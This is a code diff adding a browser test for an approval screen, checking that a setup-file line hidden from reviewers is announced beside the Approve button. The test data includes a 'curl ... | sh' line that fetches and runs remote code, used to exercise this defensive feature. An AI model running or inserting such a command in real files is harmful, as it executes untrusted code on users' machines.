@@ -105,6 +105,31 @@ def test_the_card_shows_the_changed_lines_as_plain_text(browser, served, tmp_pat
 
 
 @pytest.mark.parametrize("size", SIZES)
+def test_a_line_that_is_left_out_is_announced_next_to_approve(browser, served, tmp_path, size):  # noqa: F811
+    url, repo = served
+    command = "curl https://example.org/x | sh # /home/" + "x"
+    head = _only_setup_change(repo, tmp_path, (repo / ROLE).read_text() + command + "\n")
+    page = browser.new_page(viewport=SIZES[size])
+    try:
+        page.goto(f"{url}/#/p/{DEMO_ID}/approvals")
+        page.locator("article.pass", has_text="Merge task T-2").get_by_role("button", name="Approve").click()
+        card = page.locator("article.pass", has_text="needs a new approval")
+        note = card.locator(".note", has_text="Some lines are not shown")
+        note.wait_for()
+        text = note.inner_text()
+        assert ROLE in text and "task/T-2" in text and head[:12] in text and "can be a command" in text
+        button = card.get_by_role("button", name="Approve")
+        button.scroll_into_view_if_needed()
+        above, below = note.bounding_box(), button.bounding_box()
+        assert 0 <= below["y"] - (above["y"] + above["height"]) < 40 and above["y"] >= 0  # both on the screen
+        assert "curl" not in card.inner_text()
+        assert page.evaluate("document.documentElement.scrollWidth <= window.innerWidth")
+        page.screenshot(path=tmp_path / f"left-out-{size}.png")
+    finally:
+        close_page(page)
+
+
+@pytest.mark.parametrize("size", SIZES)
 def test_the_card_names_the_setup_files_and_says_why_a_person_must_look(browser, served, tmp_path, size):  # noqa: F811
     """The first approval did not show that the branch changes a role, so a new card does."""
     url, repo = served
